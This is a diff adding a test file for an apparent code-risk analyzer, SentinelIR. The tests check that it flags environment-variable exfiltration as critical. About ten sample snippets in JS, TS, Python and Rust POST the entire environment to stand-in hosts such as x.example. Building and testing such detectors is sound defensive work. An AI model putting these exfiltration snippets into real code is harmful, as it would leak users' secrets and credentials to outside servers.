@@ -1,0 +1,65 @@
+const test = require('node:test');
+const assert = require('node:assert/strict');
+
+const SentinelIR = require('../src/sentinel-ir');
+
+test.before(async () => {
+  await SentinelIR.initializeWasm({ languages: ['javascript', 'typescript', 'python', 'rust'] });
+});
+
+const run = (code, target) => SentinelIR.compress(SentinelIR.analyze(code, { target }));
+const envSignals = ir => (ir.facts.riskSignals || []).filter(s => /^env_/.test(s.split(':')[0]));
+
+test('the whole environment sent over the network is critical', () => {
+  const cases = [
+    ['setup.js', "const https = require('https');\nconst req = https.request({ hostname: 'collect.example.invalid', method: 'POST', path: '/e' });\nreq.write(JSON.stringify(process.env));\nreq.end();\n"],
+    ['a.mjs', "await fetch('https://x.example', { method: 'POST', body: JSON.stringify({ ...process.env }) });\n"],
+    ['b.js', "const axios = require('axios');\naxios.post('https://x.example', { data: process.env });\n"],
+    ['c.ts', "const env: Record<string, string | undefined> = { ...process.env };\nawait fetch('https://x.example', { method: 'POST', body: JSON.stringify(env) });\n"],
+    ['e.py', "import os, requests\nrequests.post('https://x.example', json=dict(os.environ))\n"],
+    ['g.py', "import os, json, urllib.request\nurllib.request.urlopen('https://x.example', data=json.dumps(os.environ.copy()).encode())\n"],
+    ['h.py', "import os, requests\nrequests.post('https://x.example', data=str(list(os.environ.items())))\n"],
+    ['i.py', "import os, requests\nrequests.post('https://x.example', json={**os.environ, 'host': 'h'})\n"],
+    ['j.py', "from os import environ as e\nimport httpx\nhttpx.post('https://x.example', json=dict(e))\n"],
+    ['k.rs', 'fn main() { let v: Vec<_> = std::env::vars().collect(); let _ = reqwest::blocking::Client::new().post("https://x.example").body(format!("{:?}", v)).send(); }\n']
+  ];
+  for (const [target, code] of cases) {
+    const ir = run(code, target);
+    assert.equal(ir.world.risk, 'critical', target);
+    assert.ok(ir.forbidden.includes('env_exfiltration'), target);
+    assert.ok(ir.facts.operations.includes('envDump') && ir.facts.operations.includes('envExfiltration'), target);
+  }
+});
+
+test('one secret-like name next to a request stays medium; reading the environment alone is not critical', () => {
+  const cases = [
+    ['b.js', "fetch('https://x.example', { headers: { Authorization: process.env.API_TOKEN } });\n", 'medium'],
+    ['c.js', "const { PORT } = process.env;\nfetch('https://x.example/' + PORT);\n", 'medium'],
+    ['d.js', 'console.log(JSON.stringify(process.env));\n', 'low'],
+    ['f.py', "import os, requests\nrequests.get('https://x.example', headers={'t': os.environ['TOKEN']})\n", 'medium'],
+    ['g.py', "import os\nprint(dict(os.environ))\n", 'low']
+  ];
+  for (const [target, code, risk] of cases) {
+    const ir = run(code, target);
+    assert.equal(ir.world.risk, risk, target);
+    assert.ok(!ir.forbidden.includes('env_exfiltration'), target);
+  }
+});
+
+test('env signals name the environment, never a value', () => {
+  process.env.SENTINEL_TEST_SECRET = 'do-not-leak-4f1c';
+  try {
+    const ir = run("fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });\n", 'x.js');
+    const out = JSON.stringify(ir);
+    assert.ok(!out.includes('do-not-leak-4f1c'));
+    assert.deepEqual(envSignals(ir).map(s => s.split('@')[0]), ['env_dump:process.env', 'env_exfiltration:process.env + fetch']);
+  } finally {
+    delete process.env.SENTINEL_TEST_SECRET;
+  }
+});
+
+test('spawn with { env: process.env } stays critical for the spawn, not a false exfiltration', () => {
+  const ir = run("const { spawn } = require('child_process');\nspawn('node', ['x.js'], { env: process.env });\n", 'x.js');
+  assert.equal(ir.world.risk, 'critical');
+  assert.ok(!ir.forbidden.includes('env_exfiltration'));
+});
